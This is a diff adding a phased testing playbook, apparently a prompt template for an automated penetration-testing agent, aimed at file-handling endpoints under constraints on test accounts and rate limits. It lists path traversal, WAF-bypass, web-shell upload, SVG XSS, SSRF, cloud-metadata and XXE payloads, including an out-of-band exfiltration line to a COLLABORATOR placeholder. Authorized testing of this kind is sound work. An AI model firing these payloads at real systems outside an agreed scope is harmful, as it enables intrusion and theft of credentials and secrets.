@@ -1,0 +1,112 @@
+## Phase 1: File-Handling Endpoint Discovery
+### Objective
+Map every endpoint that handles files (upload, download, serve, export, import)
+### Test Cases
+1. Find download endpoints: /download, /export, /file, /attachment, /cdn, /static, /media
+2. Find upload endpoints: /upload, /import, /attach, /avatar, /profile-photo
+3. Find file-serving params: ?file=, ?path=, ?name=, ?doc=, ?template=, ?page=, ?include=
+4. Find export endpoints: /export/csv, /export/pdf, /report/generate
+5. Find import endpoints: /import, /bulk-upload, /data-import
+### Skills
+Invoke: hunt-lfi, hunt-file-upload, hunt-api-misconfig, hunt-auth-bypass, hunt-misc
+
+## Phase 2: Path Traversal — Basic
+### Objective
+Read files outside the intended directory via path traversal
+### Test Cases
+1. Basic traversal: ?file=../../../etc/passwd
+2. Absolute path: ?file=/etc/passwd
+3. Dot-dot-slash chains: ?file=....//....//....//etc/passwd
+4. URL encoding: ?file=%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd
+5. Double URL encoding: ?file=%252e%252e%252f%252e%252e%252fetc/passwd
+6. Test on EVERY parameter that takes a file path/name
+### Skills
+Invoke: hunt-lfi, hunt-auth-bypass, hunt-api-misconfig, hunt-misc, hunt-rce
+
+## Phase 3: Path Traversal — WAF Bypass
+### Objective
+Bypass WAF/input filters blocking basic traversal payloads
+### Test Cases
+1. Null byte: ?file=../../../etc/passwd%00.jpg
+2. Unicode: ?file=..%c0%af..%c0%af..%c0%afetc/passwd
+3. UTF-8 overlong: ?file=..%e0%80%af..%e0%80%afetc/passwd
+4. Mixed: ?file=..;/..;/..;/etc/passwd (Tomcat/Spring)
+5. Backslash (Windows): ?file=..\..\..\windows\win.ini
+6. URL-encoded backslash: ?file=..%5c..%5c..%5cwindows%5cwin.ini
+7. Case variation: ?file=....//....//ETC/PASSWD
+### Skills
+Invoke: hunt-lfi, hunt-auth-bypass, hunt-api-misconfig, hunt-rce, hunt-misc
+
+## Phase 4: Interesting File Targets
+### Objective
+Read high-value files if traversal is confirmed
+### Test Cases
+1. Linux: /etc/passwd, /etc/hostname, /proc/self/environ (env vars with secrets)
+2. Linux: /proc/self/cmdline, /proc/self/cwd (current working directory)
+3. Application: ../../application.yml, ../../.env, ../../config/database.yml
+4. Cloud metadata: file=http://169.254.169.254/latest/meta-data/ (SSRF via LFI)
+5. Source code: ../../app/controllers/admin_controller.rb, ../../src/main/java/...
+6. Docker: /proc/1/cgroup (container detection), /.dockerenv
+### Skills
+Invoke: hunt-lfi, hunt-ssrf, hunt-source-leak, hunt-auth-bypass, hunt-misc
+
+## Phase 5: File Upload — Type Bypass
+### Objective
+Upload malicious file types by bypassing extension/type checks
+### Test Cases
+1. Double extension: shell.php.jpg, shell.jsp.png
+2. Null byte in name: shell.php%00.jpg
+3. Content-Type manipulation: set to image/jpeg but upload PHP/JSP
+4. Magic bytes: prepend JPEG header (FF D8 FF E0) to PHP file
+5. Case variation: shell.PHp, shell.JsP, shell.aSPx
+6. Alternate extensions: .phtml, .php5, .jspx, .aspx, .shtml
+7. .htaccess upload: add handler for custom extensions
+### Skills
+Invoke: hunt-file-upload, hunt-lfi, hunt-auth-bypass, hunt-rce, hunt-misc
+
+## Phase 6: File Upload — Storage Exploitation
+### Objective
+Exploit how uploaded files are stored and served
+### Test Cases
+1. Overwrite: upload a file with path traversal in filename: ../../../etc/cron.d/evil
+2. Same-origin serving: if uploads served from same domain, test for XSS via HTML/SVG
+3. SVG upload with embedded JavaScript: <svg onload="alert(1)">
+4. Polyglot: file that is both valid image and valid HTML/JS
+5. File size: upload extremely large file (100MB+) for DoS
+6. File name: test injection in filename (SQLi, XSS, command injection)
+### Skills
+Invoke: hunt-file-upload, hunt-xss, hunt-lfi, hunt-rce, hunt-misc
+
+## Phase 7: SSRF via File Operations
+### Objective
+Trigger server-side requests via file-related functionality
+### Test Cases
+1. URL as file: ?file=http://127.0.0.1:8080/admin
+2. URL in import: upload a file containing URLs the server fetches (CSV, XML, JSON)
+3. SVG with external reference: <image href="http://COLLABORATOR/"/>
+4. PDF generation with external resources: <link href="http://COLLABORATOR/">
+5. Cloud metadata via SSRF: file=http://169.254.169.254/latest/meta-data/iam/
+### Skills
+Invoke: hunt-ssrf, hunt-lfi, hunt-xxe, hunt-file-upload, hunt-misc
+
+## Phase 8: XXE via File Upload
+### Objective
+Exploit XML parsing in file upload/import features
+### Test Cases
+1. XML file upload with external entity: <!ENTITY xxe SYSTEM "file:///etc/passwd">
+2. DOCX/XLSX: modify internal XML files to include XXE payloads
+3. SVG with XXE: <!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+4. JSON → XML Content-Type swap: change Content-Type to application/xml, send XML body
+5. OOB XXE: <!ENTITY xxe SYSTEM "http://COLLABORATOR/?data=...">
+### Skills
+Invoke: hunt-xxe, hunt-file-upload, hunt-lfi, hunt-ssrf, hunt-misc
+
+---
+
+## Constraints
+1. Use ONLY provided test accounts — no other accounts
+2. All traffic through proxy {{PROXY}}
+3. Rate limit: <={{RATE_LIMIT}} req/s, use wait_for_lease()
+4. Report findings immediately with report_finding()
+5. Record coverage with record_coverage after each phase
+6. {{CONSTRAINTS}}
